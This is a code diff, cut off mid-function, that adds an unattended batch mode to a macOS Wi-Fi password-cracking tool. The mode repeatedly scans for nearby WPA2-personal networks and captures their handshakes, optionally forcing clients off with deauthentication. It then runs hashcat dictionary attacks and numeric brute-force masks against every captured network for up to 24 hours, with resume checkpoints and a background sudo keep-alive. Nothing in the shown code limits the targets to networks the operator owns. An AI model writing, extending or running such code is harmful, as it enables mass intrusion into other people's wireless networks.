@@ -47,9 +47,11 @@ import signal
 import subprocess
 import re
 import argparse
+from contextlib import ExitStack
 import os
 import sys
 import logging
+import math
 import configparser
 import shutil
 import platform
@@ -57,9 +59,15 @@ import threading
 import time
 import json
 import tempfile
+from pathlib import Path
+from offline_jobs import (
+    STATE_VERSION, CheckpointRunner, OfflineScheduler, RunDirectoryLock,
+    TaskOutcome, atomic_json, confined_artifact_path, file_fingerprint, load_run_state,
+    recover_orphan, resolve_resume_directory,
+)
 from os.path import expanduser, join, exists, dirname, abspath
 from time import sleep
-from typing import List, Dict, Tuple, Optional, Any, Union
+from typing import List, Dict, Tuple, Optional, Any, Union, Callable
 
 BASE_DIR = dirname(abspath(__file__))
 
@@ -372,10 +380,6 @@ def check_macos_venv_issue():
         pass
 
 
-# Check for macOS 15+ venv issue early
-check_macos_venv_issue()
-
-
 # --- Tool Path Detection Helpers ---
 
 def find_tool_path(tool_name: str, manual_locations: List[str] = None) -> Optional[str]:
@@ -538,6 +542,96 @@ def get_default_tool_paths() -> Dict[str, str]:
     return paths
 
 
+class SudoSession:
+    """Authenticate once and renew the current terminal's sudo credentials."""
+
+    REFRESH_INTERVAL = 30
+
+    def __init__(self, logger):
+        self.log = logger
+        self.stop_event = threading.Event()
+        self.thread = None
+        self.error = None
+
+    def ensure(self) -> bool:
+        if self.error:
+            self.log.error(self.error)
+            return False
+        if self.thread is not None:
+            return self._refresh()
+
+        self.log.info("Authenticating sudo once for this run...")
+        try:
+            result = subprocess.run(['sudo', '-v'])
+        except OSError as error:
+            self.error = f"Could not start sudo: {error}"
+            self.log.error(self.error)
+            return False
+        if result.returncode != 0:
+            self.error = "sudo authentication failed."
+            self.log.error(self.error)
+            return False
+
+        self.thread = threading.Thread(target=self._keep_alive, daemon=True)
+        self.thread.start()
+        return True
+
+    def _refresh(self) -> bool:
+        try:
+            result = subprocess.run(
+                ['sudo', '-n', '-v'], stdout=subprocess.DEVNULL,
+                stderr=subprocess.PIPE, text=True, timeout=10,
+            )
+            if result.returncode != 0:
+                detail = (result.stderr or '').strip()
+                self.error = f"sudo credentials could not be renewed: {detail}"
+        except (OSError, subprocess.TimeoutExpired) as error:
+            self.error = f"sudo credential renewal failed: {error}"
+        if self.error:
+            self.log.error(self.error)
+            self.stop_event.set()
+            return False
+        return True
+
+    def _keep_alive(self):
+        while not self.stop_event.wait(self.REFRESH_INTERVAL):
+            if not self._refresh():
+                break
+
+    def close(self):
+        self.stop_event.set()
+        if self.thread is not None:
+            self.thread.join(timeout=12)
+
+
+def parse_bssid(value: str) -> str:
+    normalized = value.lower().replace('-', ':')
+    if not re.fullmatch(r'(?:[0-9a-f]{2}:){5}[0-9a-f]{2}', normalized):
+        raise argparse.ArgumentTypeError(f"Invalid BSSID: {value}")
+    return normalized
+
+
+def positive_seconds(value: str) -> int:
+    seconds = int(value)
+    if seconds <= 0:
+        raise argparse.ArgumentTypeError("Timeout must be greater than zero")
+    return seconds
+
+
+def nonnegative_rounds(value: str) -> int:
+    rounds = int(value)
+    if rounds < 0:
+        raise argparse.ArgumentTypeError("Rounds must be zero or greater")
+    return rounds
+
+
+def positive_hours(value: str) -> float:
+    hours = float(value)
+    if not math.isfinite(hours * 3600) or hours <= 0:
+        raise argparse.ArgumentTypeError("Run hours must be a finite value greater than zero")
+    return hours
+
+
 class ConfigManager:
     """Manages configuration file operations."""
     
@@ -567,6 +661,9 @@ class ConfigManager:
             "capture_file": "capture.pcap",
             "hashcat_file": "capture.hc22000",
             "auth_timeout": "60",
+            "capture_timeout": "600",
+            "rounds": "0",
+            "run_hours": "24",
             "cleanup": "false",
         }
 
@@ -655,6 +752,30 @@ class WiFiCracker:
             args: Command-line arguments parsed by argparse
         """
         self.args = args
+        self.resume_document = None
+        self._explicit_batch = getattr(args, 'batch', None) is not None
+        if getattr(args, 'resume', None) is not None:
+            if args.network_index is not None:
+                raise ValueError('--resume cannot be combined with --network-index')
+            directory = resolve_resume_directory(args.output_dir, args.resume)
+            args.resume = str(directory)
+            self.resume_document = load_run_state(directory)
+            saved = self.resume_document.get('config', {})
+            explicit_cracking = args.mode is not None and not args.capture_only
+            if args.batch is None:
+                args.batch = list(saved.get('batch_bssids', []))
+            for name in ('mode', 'wordlist', 'pattern', 'capture_tool', 'interface',
+                         'capture_timeout', 'handshake_grace', 'exclude_ssid', 'capture_file', 'hashcat_file',
+                         'bruteforce_fallback', 'fallback_min_digits',
+                         'fallback_max_digits', 'fallback_slice'):
+                if getattr(args, name, None) is None and name in saved:
+                    setattr(args, name, saved[name])
+            for name in ('optimize', 'deauth', 'cleanup', 'capture_only'):
+                if name == 'capture_only' and explicit_cracking:
+                    continue
+                if not getattr(args, name, False) and name in saved:
+                    setattr(args, name, saved[name])
+        self.batch_mode = getattr(args, 'batch', None) is not None
         
         # Load config if specified or available
         self.config_manager = ConfigManager()
@@ -664,6 +785,15 @@ class WiFiCracker:
         self._apply_config_to_args()
         
         self.setup_logging()
+        self.sudo_session = SudoSession(self.log)
+        self.last_hashcat_returncode = None
+        self.last_hashcat_outcome = None
+        self.batch_directory = None
+        self.batch_stop_event = None
+        self._save_offline_state = None
+        self._active_process = None
+        self.offline_scheduler = None
+        self.offline_runner = CheckpointRunner(logger=self.log)
         self.setup_tools()
         self.networks = []
         self.saved_ssid = None  # Track disconnected network for reconnection
@@ -671,8 +801,11 @@ class WiFiCracker:
         self.resolved_interface = None
 
         # Initialize CoreWLAN
-        self.cwlan_client = CoreWLAN.CWWiFiClient.sharedWiFiClient()
-        self.cwlan_interface = self.cwlan_client.interface()
+        self.cwlan_client = None
+        self.cwlan_interface = None
+        if not (self.batch_mode and self.args.dry_run):
+            self.cwlan_client = CoreWLAN.CWWiFiClient.sharedWiFiClient()
+            self.cwlan_interface = self.cwlan_client.interface()
         
         # Output files (from config or defaults)
         self.capture_file = self.args.capture_file
@@ -689,7 +822,46 @@ class WiFiCracker:
         """Apply configuration values to args if not specified on command line."""
         # Helper to convert string to boolean
         def str_to_bool(s: str) -> bool:
-            return s.lower() in ('true', 'yes', '1', 'on')
+            return s if isinstance(s, bool) else str(s).lower() in ('true', 'yes', '1', 'on')
+
+        self.args.capture_only = getattr(self.args, 'capture_only', False)
+        self.args.output_dir = getattr(self.args, 'output_dir', join(BASE_DIR, 'captures'))
+        self.args.exclude_ssid = list(dict.fromkeys(
+            ['HUAWEI_WLAN'] + (getattr(self.args, 'exclude_ssid', None) or [])))
+        for name, default in (('fallback_min_digits', 8), ('fallback_max_digits', 10), ('fallback_slice', 300)):
+            if getattr(self.args, name, None) is None:
+                setattr(self.args, name, int(self.config.get(name, default)))
+        if not 8 <= self.args.fallback_min_digits <= self.args.fallback_max_digits <= 63:
+            raise ValueError('Fallback digits must satisfy 8 <= minimum <= maximum <= 63')
+        if self.args.fallback_slice <= 0:
+            raise ValueError('fallback_slice must be greater than zero')
+        if getattr(self.args, 'bruteforce_fallback', None) is None:
+            self.args.bruteforce_fallback = str_to_bool(self.config.get('bruteforce_fallback', True))
+        if getattr(self.args, 'capture_timeout', None) is None:
+            self.args.capture_timeout = int(self.config.get('capture_timeout', 600))
+        if self.args.capture_timeout <= 0:
+            raise ValueError("capture_timeout must be greater than zero")
+        if getattr(self.args, 'rounds', None) is None:
+            self.args.rounds = int(self.config.get('rounds', 0))
+        if self.args.rounds < 0:
+            raise ValueError("rounds must be zero or greater")
+        if getattr(self.args, 'run_hours', None) is None:
+            self.args.run_hours = float(self.config.get('run_hours', 24))
+        if not math.isfinite(self.args.run_hours * 3600) or self.args.run_hours <= 0:
+            raise ValueError("run_hours must be a finite value greater than zero")
+        if self.batch_mode and not self.args.capture_only:
+            if self.args.mode is None:
+                self.args.mode = 1
+            if self.args.mode == 1 and self.args.wordlist is None:
+                self.args.wordlist = self.config.get(
+                    'wordlist', join(BASE_DIR, 'wordlists', 'wpa-dictionary.txt'))
+            if not self.args.dry_run:
+                if self.args.mode == 1 and not os.path.isfile(expanduser(self.args.wordlist)):
+                    raise ValueError(f"Wordlist not found: {self.args.wordlist}. Supply -w FILE.")
+                if self.args.mode == 2 and not self.args.pattern:
+                    raise ValueError("Batch brute-force mode requires -p PATTERN.")
+        if self.args.wordlist:
+            self.args.wordlist = expanduser(self.args.wordlist)
 
         # Set defaults for required arguments (always needed, even without config)
         if self.args.capture_file is None:
@@ -779,12 +951,20 @@ class WiFiCracker:
         # Decide capture tool (prefer airsnare — actively maintained)
         if preferred_capture:
             self.capture_tool = preferred_capture
+        elif (self.batch_mode and not self.args.deauth
+              and not self.args.airsnare_path and not self.args.zizzania_path):
+            self.capture_tool = 'tcpdump'
         else:
             self.capture_tool = 'airsnare' if is_executable(a_path) else 'zizzania'
 
         # Assign capture path
         if self.capture_tool == 'zizzania':
             self.capture_path = z_path
+        elif self.capture_tool == 'tcpdump':
+            self.capture_path = shutil.which('tcpdump') or '/usr/sbin/tcpdump'
+            if self.args.deauth:
+                raise ValueError("tcpdump supports passive capture. Use a deauth-capable backend for -d.")
+            self.log.info("Using packet-buffered tcpdump for batch passive capture.")
         else:
             self.capture_path = a_path
 
@@ -799,7 +979,7 @@ class WiFiCracker:
                 sys.exit(1)
 
         # If auto-selected airsnare because zizzania missing, log hint
-        if not preferred_capture and self.capture_tool != 'zizzania':
+        if not preferred_capture and self.capture_tool == 'airsnare':
             if not is_executable(z_path):
                 self.log.info("zizzania not found; falling back to airsnare. Build zizzania to use it by default.")
 
@@ -817,7 +997,7 @@ class WiFiCracker:
         if not self.args.dry_run:
             missing_tools = []
 
-            if not exists(self.hashcat_path):
+            if not self.args.capture_only and self.args.mode != 3 and not exists(self.hashcat_path):
                 missing_tools.append(f"hashcat: {self.hashcat_path}")
                 homebrew_hashcat = find_tool_path('hashcat')
                 if homebrew_hashcat:
@@ -884,6 +1064,9 @@ class WiFiCracker:
             self.resolved_interface = candidates[0]
             return self.resolved_interface
         elif len(candidates) > 1:
+            if self.batch_mode:
+                self.log.error("Multiple Wi-Fi interfaces found. Select one with -i INTERFACE.")
+                return None
             print("\nDetected Wi-Fi interfaces:")
             for idx, name in enumerate(candidates, start=1):
                 print(f"  {idx}) {name}")
@@ -963,12 +1146,7 @@ class WiFiCracker:
         # 2) Privileged fallback: re-invoke airjack under sudo.
         self.log.warning("Monitor mode needs elevated privileges here; requesting sudo "
                          "(this is the same elevation the capture step uses)...")
-        try:
-            if subprocess.run(["sudo", "-v"]).returncode != 0:
-                self.log.error("sudo authentication failed; cannot recover BSSIDs.")
-                return []
-        except Exception as e:
-            self.log.error(f"Could not run sudo: {e}")
+        if not self.sudo_session.ensure():
             return []
 
         # The child runs as root but must import scapy/CoreWLAN, which are often
@@ -1013,7 +1191,7 @@ class WiFiCracker:
 
     def _merge_recovered_bssids(self, recovered) -> None:
         """Fill missing BSSIDs on self.networks from monitor-mode results,
-        matching by SSID (channel as tie-breaker) and falling back to a
+        matching by SSID and channel and falling back to a
         channel-only match for hidden SSIDs."""
         missing_before = sum(1 for n in self.networks if not n['bssid'])
         by_ssid = {}
@@ -1035,11 +1213,6 @@ class WiFiCracker:
                 if r['bssid'] not in used and r.get('channel') == net['channel_number']:
                     pick = r
                     break
-            if pick is None:                     # same SSID, any channel
-                for r in cands:
-                    if r['bssid'] not in used:
-                        pick = r
-                        break
             if pick is None and (not net['ssid'] or net['ssid'] == "<hidden>"):
                 # Hidden SSID only: match by channel, but ONLY to a recovered AP
                 # that is itself hidden (ssid-less). We must not grab a named
@@ -1071,12 +1244,14 @@ class WiFiCracker:
                 pass
             for r in leftovers:
                 ch = r.get('channel')
+                channel_object = chan_objs.get(ch)
                 self.networks.append({
                     'ssid': r['ssid'],
                     'bssid': r['bssid'].upper(),
                     'rssi': r.get('rssi'),
-                    'channel_object': chan_objs.get(ch),
+                    'channel_object': channel_object,
                     'channel_number': ch if isinstance(ch, int) else '-',
+                    'channel_band': channel_object.channelBand() if channel_object else None,
                     'security': 'Unknown',
                 })
                 used.add(r['bssid'])
@@ -1427,21 +1602,24 @@ class WiFiCracker:
                         self.log.warning(f"Currently connected to: '{current_ssid}'")
 
                     # Ask user if they want to disconnect
-                    print("\n" + "="*70)
-                    print("⚠️  WiFi Interface Busy")
-                    print("="*70)
-                    print("\nThe WiFi interface is currently in use.")
-                    if current_ssid:
-                        print(f"Connected to: {current_ssid}")
-                    print("\nTo scan for networks, we need to disconnect temporarily.")
-                    print("You can reconnect after the scan completes.")
-                    print("\nDisconnect and continue? [y/N]: ", end="", flush=True)
-
-                    try:
-                        user_input = input().strip().lower()
-                    except (KeyboardInterrupt, EOFError):
-                        print("\nAborted by user")
-                        return False
+                    if self.batch_mode:
+                        self.log.info("Temporarily disconnecting to free the Wi-Fi interface...")
+                        user_input = 'y'
+                    else:
+                        print("\n" + "="*70)
+                        print("⚠️  WiFi Interface Busy")
+                        print("="*70)
+                        print("\nThe WiFi interface is currently in use.")
+                        if current_ssid:
+                            print(f"Connected to: {current_ssid}")
+                        print("\nTo scan for networks, we need to disconnect temporarily.")
+                        print("You can reconnect after the scan completes.")
+                        print("\nDisconnect and continue? [y/N]: ", end="", flush=True)
+                        try:
+                            user_input = input().strip().lower()
+                        except (KeyboardInterrupt, EOFError):
+                            print("\nAborted by user")
+                            return False
 
                     if user_input == 'y':
                         # Disconnect from network
@@ -1451,7 +1629,8 @@ class WiFiCracker:
                             return False
 
                         # Store the SSID for later reconnection
-                        self.saved_ssid = saved_ssid
+                        if not self.saved_ssid:
+                            self.saved_ssid = saved_ssid
 
                         # Wait longer for interface to become free (macOS needs time to release the interface)
                         self.log.info("Waiting for interface to become available...")
@@ -1535,6 +1714,7 @@ class WiFiCracker:
                         'rssi': result.rssiValue(),
                         'channel_object': cw_channel,
                         'channel_number': cw_channel.channelNumber() if cw_channel else '-',
+                        'channel_band': cw_channel.channelBand() if cw_channel else None,
                         'security': security
                     }
                     self.networks.append(network_info)
@@ -1637,9 +1817,619 @@ class WiFiCracker:
         except (ValueError, EOFError, KeyboardInterrupt):
             self.log.error("\nInvalid input or interrupted.")
             return -1
+
+    @staticmethod
+    def _base_ssid(ssid: str) -> str:
+        return re.sub(r'[_\- ]?5g(?:hz)?$', '', ssid, flags=re.IGNORECASE)
+
+    def select_batch_networks(self) -> List[Dict[str, Any]]:
+        """Select BSSIDs across both Wi-Fi bands, then sort by RSSI."""
+        excluded = {self._base_ssid(ssid) for ssid in self.args.exclude_ssid}
+        requested = set(self.args.batch or [])
+        selected = []
+        for network in self.networks:
+            if not network.get('bssid'):
+                continue
+            if requested and network['bssid'].lower() not in requested:
+                continue
+            ssid = network['ssid']
+            base_ssid = self._base_ssid(ssid)
+            if base_ssid in excluded:
+                self.log.info(f"Skipping excluded SSID: {ssid}")
+                continue
+            security = network.get('security', '').lower()
+            if security in ('open', 'none') or 'enterprise' in security:
+                self.log.info(f"Skipping network without a WPA personal password: {ssid}")
+                continue
+            if 'wpa3' in security and 'wpa2' not in security:
+                self.log.info(f"Skipping WPA3-only network: {ssid}")
+                continue
+            selected.append(network)
+        return sorted(
+            selected,
+            key=lambda network: network['rssi'] if network['rssi'] is not None else -999,
+            reverse=True,
+        )
+
+    @staticmethod
+    def _save_batch_results(path: str, results: List[Dict[str, Any]],
+                            progress: Optional[Dict[str, Any]] = None) -> None:
+        summary = {'results': results}
+        if progress is not None:
+            summary.update(progress)
+        atomic_json(path, summary, backup=False)
+
+    def _batch_config(self):
+        names = ('mode', 'wordlist', 'pattern', 'capture_tool', 'interface',
+                 'capture_timeout', 'handshake_grace', 'exclude_ssid', 'capture_file', 'hashcat_file',
+                 'hashcat_path', 'airsnare_path', 'zizzania_path',
+                 'bruteforce_fallback', 'fallback_min_digits', 'fallback_max_digits',
+                 'fallback_slice', 'optimize', 'deauth', 'cleanup', 'capture_only')
+        config = {name: getattr(self.args, name, None) for name in names}
+        config['hashcat_path'] = self.hashcat_path
+        config['batch_bssids'] = list(self.args.batch or [])
+        return config
+
+    def _export_recovered(self, hashcat_file):
+        recovered = join(dirname(hashcat_file), 'recovered.txt')
+        temporary = recovered + '.tmp'
+        try:
+            export = subprocess.run(
+                [self.hashcat_path, '-m', '22000', '--show', hashcat_file,
+                 '--potfile-path', join(self.batch_directory, 'hashcat.potfile'),
+                 '--outfile', temporary, '--outfile-format', '2'],
+                capture_output=True, text=True, stdin=subprocess.DEVNULL, timeout=30)
+            if export.returncode == 0 and exists(temporary) and os.path.getsize(temporary) > 0:
+                os.replace(temporary, recovered)
+                return True
+            return False
+        finally:
+            if exists(temporary):
+                os.remove(temporary)
+
+    @staticmethod
+    def _saved_hash_rows(path, bssid):
+        if not path or not os.path.isfile(path):
+            return []
+        rows = []
+        with open(path, encoding='utf-8', errors='replace') as stream:
+            for line in stream:
+                fields = line.rstrip().split('*')
+                if len(fields) > 5 and fields[0] == 'WPA' and fields[3].lower() == bssid.replace(':', ''):
+                    rows.append(line.rstrip() + '\n')
+        return rows
+
+    def _reconcile_saved_results(self, results, guess_enabled):
+        selected = set(self.args.batch or [])
+        excluded = {self._base_ssid(ssid) for ssid in self.args.exclude_ssid}
+        by_bssid = {result['bssid']: result for result in results}
+        for folder in Path(self.batch_directory).iterdir():
+            if not folder.is_dir() or not re.fullmatch(r'(?:[0-9a-fA-F]{2}-){5}[0-9a-fA-F]{2}', folder.name):
+                continue
+            bssid = folder.name.replace('-', ':').lower()
+            if bssid in by_bssid or (selected and bssid not in selected):
+                continue
+            hashes = str(folder / os.path.basename(self.hashcat_file))
+            rows = self._saved_hash_rows(hashes, bssid)
+            if rows:
+                try:
+                    ssid = bytes.fromhex(rows[0].split('*')[5]).decode('utf-8', errors='replace')
+                except ValueError:
+                    ssid = ''
+                result = {'bssid': bssid, 'ssid': ssid, 'rssi': None, 'status': 'captured',
+                          'hashcat_file': hashes,
+                          'capture_file': str(folder / os.path.basename(self.capture_file))}
+                results.append(result)
+                by_bssid[bssid] = result
+                self.log.info('Recovered captured-but-unqueued AP from disk: %s', bssid)
+        original_capture, original_hashes = self.capture_file, self.hashcat_file
+        try:
+            for result in results:
+                bssid = result['bssid']
+                result.pop('_recovered_verified', None)
+                result['excluded'] = bool((selected and bssid not in selected)
+                                          or self._base_ssid(result.get('ssid', '')) in excluded)
+                if result['excluded']:
+                    continue
+                folder = join(self.batch_directory, bssid.replace(':', '-'))
+                result.setdefault('hashcat_file', join(folder, os.path.basename(original_hashes)))
+                result.setdefault('capture_file', join(folder, os.path.basename(original_capture)))
+                rows = self._saved_hash_rows(result['hashcat_file'], bssid)
+                if not rows and result.get('status') == 'captured':
+                    recovered = result.get('recovered_file', join(folder, 'recovered.txt'))
+                    if (result.get('guess_status') == 'recovered' and os.path.isfile(recovered)
+                            and os.path.getsize(recovered) > 0):
+                        self.log.info('Already recovered AP retained after input cleanup: %s', bssid)
+                        continue
+                    for raw in (result.get('capture_file'), result.get('channel_capture_file')):
+                        if raw and os.path.isfile(raw):
+                            os.makedirs(folder, mode=0o700, exist_ok=True)
+                            self.capture_file, self.hashcat_file = raw, result['hashcat_file']
+                            if self._convert_captures([bssid], quiet=True):
+                                rows = self._saved_hash_rows(result['hashcat_file'], bssid)
+                                self.log.info('Restored hash input from saved capture for %s', bssid)
+                                break
+                if rows:
+                    result['status'] = 'captured'
+                    if (guess_enabled and exists(join(self.batch_directory, 'hashcat.potfile'))
+                            and self._export_recovered(result['hashcat_file'])):
+                        result['_recovered_verified'] = True
+                        result.update(guess_status='recovered', recovered_file=join(folder, 'recovered.txt'))
+                elif result.get('status') == 'captured':
+                    result['status'] = 'pending'
+                    self.log.warning('Saved AP has no usable input; capture will be retried: %s', bssid)
+        finally:
+            self.capture_file, self.hashcat_file = original_capture, original_hashes
+
+    def _cleanup_allowed(self, result, guess_enabled):
+        if result.get('excluded') or result.get('status') != 'captured' or result.get('capture_error'):
+            return False
+        if not guess_enabled:
+            return True
+        if result.get('guess_status') == 'recovered':
+            return True
+        if result.get('guess_status') != 'exhausted':
+            return False
+        stages = result.get('offline', {}).get('fallback', {})
+        if any(stage.get('status') not in ('exhausted', 'recovered') for stage in stages.values()):
+            return False
+        if not self.args.bruteforce_fallback or self.args.mode != 1:
+            return True
+        return all(stages.get(str(digits), {}).get('status') in ('exhausted', 'recovered')
+                   for digits in range(self.args.fallback_min_digits, self.args.fallback_max_digits + 1))
+
+    def run_batch(self) -> int:
+        if self.args.dry_run:
+            if getattr(self.args, 'resume', None):
+                self.log.info('DRY RUN: Would resume %s, preserve completed work and rescan current channels', self.args.resume)
+            return self._run_batch_directory(None, self.resume_document)
+        parent = Path(self.args.output_dir).expanduser().resolve()
+        parent.mkdir(parents=True, mode=0o700, exist_ok=True)
+        directory = self.args.resume if getattr(self.args, 'resume', None) else tempfile.mkdtemp(
+            prefix=time.strftime('%Y%m%d-%H%M%S-'), dir=parent)
+        with RunDirectoryLock(directory):
+            saved = load_run_state(directory) if getattr(self.args, 'resume', None) else None
+            recover_orphan(saved.get('active_process') if saved else None, self.log)
+            self.batch_stop_event = threading.Event()
+            handler = logging.FileHandler(join(directory, 'run.log'), encoding='utf-8')
+            handler.setFormatter(logging.Formatter('%(asctime)s [%(levelname)s] %(message)s'))
+            self.log.addHandler(handler)
+            previous_signals = {}
+            if threading.current_thread() is threading.main_thread():
+                def stop_from_signal(number, frame):
+                    self.batch_stop_event.set()
+                    raise KeyboardInterrupt
+                for number in (signal.SIGINT, signal.SIGTERM, signal.SIGHUP):
+                    previous_signals[number] = signal.signal(number, stop_from_signal)
+            try:
+                return self._run_batch_directory(str(Path(directory).resolve()), saved)
+            finally:
+                self.batch_stop_event.set()
+                for number, old in previous_signals.items():
+                    signal.signal(number, old)
+                self.log.removeHandler(handler)
+                handler.close()
+                self._save_offline_state = None
+                self.offline_scheduler = None
+
+    def _run_batch_directory(self, directory, saved) -> int:
+        """Rescan and capture multiple rounds with concurrent offline guessing."""
+        if self.args.dry_run:
+            rounds = str(self.args.rounds) if self.args.rounds else 'unlimited'
+            self.log.info(f"DRY RUN: Would rescan before each round, with {rounds} rounds and a {self.args.run_hours:g}h scan/capture limit.")
+            self.log.info("DRY RUN: Would group selected APs by band and channel, listen to each group together, and visit strongest groups first.")
+            for bssid in dict.fromkeys(self.args.batch or []):
+                self.log.info(f"DRY RUN: Would capture {bssid} for up to {self.args.capture_timeout}s")
+            if not self.args.capture_only:
+                self.log.info(f"DRY RUN: Would guess offline as each AP is verified, alongside capture, in mode {self.args.mode} using {self.args.wordlist or self.args.pattern}")
+                if self.args.mode == 1 and self.args.bruteforce_fallback:
+                    self.log.info('DRY RUN: Idle fallback uses %d-%d numeric digits, %ds slices; dictionaries preempt and checkpoints resume',
+                                  self.args.fallback_min_digits, self.args.fallback_max_digits, self.args.fallback_slice)
+            return 0
+
+        started_at = time.monotonic()
+        deadline = started_at + self.args.run_hours * 3600
+        self.batch_directory = directory
+        summary_path = join(directory, 'summary.json')
+        state_path = join(directory, 'state.json')
+        original_capture = self.capture_file
+        original_hashcat = self.hashcat_file
+        results = [dict(item) for item in (saved or {}).get('results', []) if isinstance(item, dict)]
+        for result in results:
+            result['bssid'] = parse_bssid(result['bssid'])
+        targets = []
+        progress = dict((saved or {}).get('progress', {}))
+        progress.setdefault('rounds_completed', 0)
+        progress['stop_reason'] = None
+        progress['run_hours'] = self.args.run_hours
+        previous_elapsed = progress.get('total_elapsed_seconds', progress.get('elapsed_seconds', 0))
+        results_lock = threading.RLock()
+        stop_guessing = self.batch_stop_event
+        guess_enabled = not self.args.capture_only and self.args.mode != 3
+        config = self._batch_config()
+        tool_fingerprint = file_fingerprint(self.hashcat_path) if os.path.isfile(self.hashcat_path) else 'missing'
+        config['hashcat_binary_sha256'] = tool_fingerprint
+        if guess_enabled and Path(self.hashcat_path).name == 'hashcat':
+            try:
+                version = subprocess.run([self.hashcat_path, '--version'], capture_output=True,
+                                         text=True, timeout=5)
+                config['hashcat_version'] = version.stdout.strip()
+            except (OSError, subprocess.SubprocessError):
+                config['hashcat_version'] = 'unknown'
+        else:
+            config['hashcat_version'] = 'custom executable'
+        self._active_process = None
+
+        def save_results():
+            with results_lock:
+                progress['elapsed_seconds'] = max(0, time.monotonic() - started_at)
+                progress['total_elapsed_seconds'] = previous_elapsed + progress['elapsed_seconds']
+                atomic_json(state_path, {
+                    'schema_version': STATE_VERSION, 'run_id': Path(directory).name,
+                    'run_directory': directory,
+                    'config': config, 'results': results, 'progress': progress,
+                    'active_process': self._active_process,
+                })
+                self._save_batch_results(summary_path, results, progress)
+
+        self._save_offline_state = save_results
+        if saved is not None:
+            self.log.info('Resuming batch output: %s (%s)', directory, saved.get('_loaded_from'))
+            self._reconcile_saved_results(results, guess_enabled)
+        else:
+            self.log.info('Batch output: %s', directory)
+        results_by_bssid = {result['bssid']: result for result in results}
+        save_results()
+        rounds = str(self.args.rounds) if self.args.rounds else 'unlimited'
+        self.log.info(f'Batch limits: {rounds} rounds, {self.args.run_hours:g}h for this start/resume')
+        guess_thread = None
+
+        def execute(task, preempt, rotate):
+            self.last_hashcat_returncode = None
+            self.last_hashcat_outcome = None
+            if task.kind == 'dictionary':
+                success = self.crack_capture(hashcat_file=task.result['hashcat_file'],
+                                             stop_event=stop_guessing, task=task)
+            else:
+                command = [self.hashcat_path, '-m', '22000', '-a', '3',
+                           task.result['hashcat_file'], '?d' * task.digits, '--markov-disable']
+                if self.args.optimize:
+                    command.append('-O')
+                success = self._run_hashcat(command, hashcat_file=task.result['hashcat_file'],
+                                           stop_event=stop_guessing, task=task,
+                                           preempt_event=preempt, deadline=deadline,
+                                           slice_seconds=self.args.fallback_slice, rotate=rotate)
+            if self.last_hashcat_outcome is not None:
+                return self.last_hashcat_outcome
+            code = self.last_hashcat_returncode
+            if not success:
+                return TaskOutcome('interrupted' if stop_guessing.is_set() else 'failed', code or -1)
+            return TaskOutcome('exhausted' if code == 1 else 'recovered', code or 0)
+
+        if guess_enabled:
+            self.offline_scheduler = OfflineScheduler(
+                results, execute, wordlist=self.args.wordlist, mode=self.args.mode,
+                fallback=self.args.bruteforce_fallback,
+                min_digits=self.args.fallback_min_digits, max_digits=self.args.fallback_max_digits,
+                slice_seconds=self.args.fallback_slice, deadline=deadline,
+                stop_event=stop_guessing, lock=results_lock, snapshot=save_results,
+                logger=self.log, tool_fingerprint=tool_fingerprint,
+                options_fingerprint=json.dumps({'mode': self.args.mode, 'pattern': self.args.pattern,
+                                                'optimize': self.args.optimize,
+                                                'fallback_charset': 'digits', 'markov_disable': True}, sort_keys=True))
+            guess_thread = self.offline_scheduler
+            for result in results:
+                if (result.get('status') == 'captured' and not result.get('excluded')
+                        and os.path.isfile(result.get('hashcat_file', ''))):
+                    self.offline_scheduler.submit(result)
+
+        def publish_hashes(hashes):
+            with results_lock:
+                for network in targets:
+                    result = results_by_bssid[network['bssid'].lower()]
+                    if result['bssid'] not in hashes or result['status'] == 'captured':
+                        continue
+                    temporary_file = result['hashcat_file'] + '.tmp'
+                    with open(temporary_file, 'w', encoding='utf-8') as output:
+                        output.writelines(hashes[result['bssid']])
+                        output.flush()
+                        os.fsync(output.fileno())
+                    os.replace(temporary_file, result['hashcat_file'])
+                    result['status'] = 'captured'
+                    if guess_enabled:
+                        if stop_guessing.is_set():
+                            result['guess_status'] = 'interrupted'
+                        else:
+                            self.offline_scheduler.submit(result)
+                            self.log.info(f'Offline guessing queued for {result["ssid"]} ({result["bssid"]})')
+                save_results()
+
+        try:
+            if guess_enabled:
+                guess_thread.start()
+                self.log.info("Offline guessing will start as each AP is verified, alongside channel capture.")
+            previous_directories = [int(path.name.split('-')[1]) for path in Path(directory).glob('channels/round-*')
+                                    if re.fullmatch(r'round-\d+', path.name)]
+            round_number = max([progress.get('last_round', progress['rounds_completed'])] + previous_directories)
+            rounds_this_start = 0
+            while ((not self.args.rounds or rounds_this_start < self.args.rounds)
+                   and time.monotonic() < deadline and not stop_guessing.is_set()):
+                round_number += 1
+                rounds_this_start += 1
+                progress['last_round'] = round_number
+                round_started = time.monotonic()
+                remaining_hours = max(0, deadline - round_started) / 3600
+                self.log.info(f"[Round {rounds_this_start}/{rounds}] Rescanning networks, {remaining_hours:.2f}h remaining (directory round {round_number})")
+                self.capture_file = original_capture
+                self.hashcat_file = original_hashcat
+                try:
+                    scan_success = self.scan_networks()
+                    if not scan_success and self.saved_ssid and time.monotonic() < deadline:
+                        self.log.warning("Scan failed after capture. Restoring Wi-Fi before retrying the scan.")
+                        self.reconnect_to_network(self.saved_ssid)
+                        scan_success = time.monotonic() < deadline and self.scan_networks()
+                except Exception as error:
+                    scan_success = False
+                    self.log.error(f"Round {round_number} scan failed: {error}")
+                targets = self.select_batch_networks() if scan_success else []
+                found = {network['bssid'].lower() for network in self.networks
+                         if network.get('bssid')} if scan_success else set()
+                visible = {network['bssid'].lower() for network in targets}
+                groups = {}
+                with results_lock:
+                    for network in targets:
+                        bssid = network['bssid'].lower()
+                        result = results_by_bssid.get(bssid)
+                        if result is None:
+                            result = {'bssid': bssid, 'status': 'pending'}
+                            results.append(result)
+                            results_by_bssid[bssid] = result
+                        result.update(ssid=network['ssid'], rssi=network['rssi'],
+                                      channel=network['channel_number'])
+                        if result['status'] == 'captured':
+                            continue
+                        ap_dir = join(self.batch_directory, bssid.replace(':', '-'))
+                        os.makedirs(ap_dir, mode=0o700, exist_ok=True)
+                        result.update(
+                            status='pending', round=round_number,
+                            capture_file=join(ap_dir, os.path.basename(original_capture)),
+                            hashcat_file=join(ap_dir, os.path.basename(original_hashcat)),
+                        )
+                        result.pop('capture_error', None)
+                        result.pop('error', None)
+                        result.pop('conversion_log', None)
+                        key = (network.get('channel_band'), network['channel_number'])
+                        groups.setdefault(key, []).append(network)
+                    for bssid in dict.fromkeys(self.args.batch or []):
+                        if bssid not in found:
+                            if bssid not in results_by_bssid:
